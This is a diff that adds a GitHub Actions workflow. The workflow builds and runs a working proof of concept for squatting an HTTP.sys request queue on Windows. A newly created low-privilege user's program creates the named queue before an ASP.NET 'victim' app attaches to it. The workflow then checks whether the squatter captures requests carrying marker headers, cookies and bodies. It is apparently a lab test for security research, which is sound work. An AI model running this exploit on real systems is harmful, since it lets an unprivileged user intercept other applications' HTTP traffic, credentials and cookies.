@@ -1,0 +1,162 @@
+name: Windows HttpSys queue squat post-attach receive probe (net10)
+
+on:
+  push:
+    paths:
+      - '.github/workflows/win-httpsys-queue-squat2.yml'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 20
+    steps:
+      - name: Build squatter and victim app
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force C:\sq2-src | Out-Null
+          Set-Location C:\sq2-src
+          @'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net10.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          '@ | Set-Content squatter.csproj -Encoding UTF8
+          @'
+          using System.Runtime.InteropServices;
+          internal static class Program
+          {
+              [StructLayout(LayoutKind.Sequential)]
+              private struct HTTPAPI_VERSION { public ushort Major; public ushort Minor; }
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpInitialize(HTTPAPI_VERSION version, uint flags, IntPtr reserved);
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpTerminate(uint flags, IntPtr reserved);
+              [DllImport("httpapi.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+              private static extern uint HttpCreateRequestQueue(HTTPAPI_VERSION version, string? name, IntPtr securityAttributes, uint flags, out IntPtr handle);
+              [DllImport("httpapi.dll", SetLastError = true)]
+              private static extern uint HttpReceiveHttpRequest(IntPtr queue, ulong requestId, uint flags, IntPtr buffer, uint bufferLength, out uint bytesReturned, IntPtr overlapped);
+              [DllImport("kernel32.dll", SetLastError = true)]
+              private static extern bool CloseHandle(IntPtr h);
+              private static void Main()
+              {
+                  var version = new HTTPAPI_VERSION { Major = 2, Minor = 0 };
+                  Console.WriteLine($"INIT={HttpInitialize(version, 0x3, IntPtr.Zero)}");
+                  uint rc = HttpCreateRequestQueue(version, "labqueue", IntPtr.Zero, 0 /* CREATE */, out var handle);
+                  Console.WriteLine($"CREATE={rc} handle={handle != IntPtr.Zero}");
+                  if (rc != 0 || handle == IntPtr.Zero) { HttpTerminate(0x3, IntPtr.Zero); return; }
+                  Console.WriteLine("WAIT-FOR-GO");
+                  while (!System.IO.File.Exists(@"C:\sq2-pub\go.txt")) { System.Threading.Thread.Sleep(200); }
+                  Console.WriteLine("READY");
+                  const int Count = 12;
+                  var buffers = new IntPtr[Count];
+                  var tasks = new Task[Count];
+                  var results = new (uint rc, uint bytes)[Count];
+                  for (int i = 0; i < Count; i++)
+                  {
+                      buffers[i] = Marshal.AllocHGlobal(65536);
+                      int idx = i;
+                      tasks[i] = Task.Run(() => { results[idx] = (HttpReceiveHttpRequest(handle, 0, 1, buffers[idx], 65536, out uint b, IntPtr.Zero), b); });
+                  }
+                  Task.WaitAll(tasks, TimeSpan.FromSeconds(25));
+                  int found = 0; int bodyFound = 0; int received = 0;
+                  for (int i = 0; i < Count; i++)
+                  {
+                      if (!tasks[i].IsCompleted) continue;
+                      var (r, bytes) = results[i];
+                      if (r != 0 || bytes == 0) continue;
+                      received++;
+                      var raw = new byte[Math.Min((int)bytes, 65536)];
+                      Marshal.Copy(buffers[i], raw, 0, raw.Length);
+                      var ascii = System.Text.Encoding.ASCII.GetString(raw);
+                      var utf16 = System.Text.Encoding.Unicode.GetString(raw);
+                      if (ascii.Contains("L017-SECRET") || utf16.Contains("L017-SECRET") || ascii.Contains("SECRET-COOKIE")) found++;
+                      if (ascii.Contains("BODY-SECRET-BODY") || utf16.Contains("BODY-SECRET-BODY")) bodyFound++;
+                      Marshal.FreeHGlobal(buffers[i]);
+                  }
+                  Console.WriteLine($"RECEIVED={received} SECRET-FOUND={found} BODY-FOUND={bodyFound}");
+                  CloseHandle(handle);
+                  HttpTerminate(0x3, IntPtr.Zero);
+              }
+          }
+          '@ | Set-Content Program.cs -Encoding UTF8
+          dotnet publish -c Release -o C:\sq2-squatter
+          icacls C:\sq2-squatter /grant 'Users:(OI)(CI)RX' | Out-Null
+          New-Item -ItemType Directory -Force C:\sq2-app-src | Out-Null
+          Set-Location C:\sq2-app-src
+          @'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net10.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          '@ | Set-Content victimapp.csproj -Encoding UTF8
+          @'
+          using Microsoft.AspNetCore.Server.HttpSys;
+          var builder = WebApplication.CreateBuilder(args);
+          builder.WebHost.UseHttpSys(o =>
+          {
+              o.UrlPrefixes.Add("http://localhost:8099/");
+              o.RequestQueueName = "labqueue";
+              o.RequestQueueMode = RequestQueueMode.CreateOrAttach;
+              o.MaxAccepts = 1;
+          });
+          var app = builder.Build();
+          app.MapGet("/", () => "ok");
+          app.MapPost("/post", () => "ok");
+          app.Run();
+          '@ | Set-Content Program.cs -Encoding UTF8
+          dotnet publish -c Release -o C:\sq2-victim
+      - name: Standard user squats queue and waits
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $low = 'lablow7'; $pw = 'Lb!' + [guid]::NewGuid().ToString('N').Substring(0,14) + '9a'
+          net user $low $pw /add /y | Out-Null
+          Start-Service seclogon -ErrorAction SilentlyContinue
+          $sec = ConvertTo-SecureString $pw -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential("$env:COMPUTERNAME\$low", $sec)
+          New-Item -ItemType Directory -Force C:\sq2-pub | Out-Null
+          icacls C:\sq2-pub /grant "${low}:(OI)(CI)M" | Out-Null
+          $p = Start-Process -FilePath C:\sq2-squatter\squatter.exe -Credential $cred -RedirectStandardOutput C:\sq2-pub\squat-out.txt -RedirectStandardError C:\sq2-pub\squat-err.txt -PassThru
+          Set-Content C:\sq2-squat.pid $p.Id
+          for ($i=0; $i -lt 20; $i++) { if ((Test-Path C:\sq2-pub\squat-out.txt) -and ((Get-Content C:\sq2-pub\squat-out.txt -Raw) -match 'CREATE=')) { break }; Start-Sleep -Milliseconds 500 }
+          Get-Content C:\sq2-pub\squat-out.txt -ErrorAction SilentlyContinue
+      - name: Victim app attaches to squatted queue
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $p = Start-Process -FilePath dotnet -ArgumentList 'C:\sq2-victim\victimapp.dll' -WorkingDirectory C:\sq2-victim -PassThru
+          Set-Content C:\sq2-victim.pid $p.Id
+          for ($i=0; $i -lt 60; $i++) { try { $r = Invoke-WebRequest http://localhost:8099/ -UseBasicParsing -TimeoutSec 5; if ($r.StatusCode -eq 200) { Write-Host "VICTIM-UP=True"; break } } catch { }; Start-Sleep -Seconds 1 }
+      - name: Signal, send marker traffic, collect
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          Set-Content C:\sq2-pub\go.txt 'go'
+          for ($i=0; $i -lt 20; $i++) { if ((Test-Path C:\sq2-pub\squat-out.txt) -and ((Get-Content C:\sq2-pub\squat-out.txt -Raw) -match 'READY')) { break }; Start-Sleep -Milliseconds 500 }
+          Start-Sleep -Seconds 1
+          1..20 | ForEach-Object -Parallel {
+              try { Invoke-WebRequest 'http://localhost:8099/post' -Method Post -Body 'BODY-SECRET-BODY' -ContentType 'text/plain' -UseBasicParsing -TimeoutSec 10 -Headers @{ 'X-Lab-Secret'='L017-SECRET'; 'Cookie'='lab=SECRET-COOKIE' } | Out-Null } catch { }
+          } -ThrottleLimit 20
+          $squatPid = [int](Get-Content C:\sq2-squat.pid)
+          try { Wait-Process -Id $squatPid -Timeout 30 -ErrorAction SilentlyContinue } catch { }
+          Write-Host 'SQUAT2-OUTPUT:'
+          Get-Content C:\sq2-pub\squat-out.txt -ErrorAction SilentlyContinue
+          Get-Content C:\sq2-pub\squat-err.txt -ErrorAction SilentlyContinue
+      - name: Stop processes
+        shell: pwsh
+        run: |
+          try { Stop-Process -Id (Get-Content C:\sq2-victim.pid) -Force -ErrorAction SilentlyContinue } catch { }
+          try { Stop-Process -Id (Get-Content C:\sq2-squat.pid) -Force -ErrorAction SilentlyContinue } catch { }
+          Write-Host 'HTTPSYS-QUEUE-SQUAT2-COMPLETE'
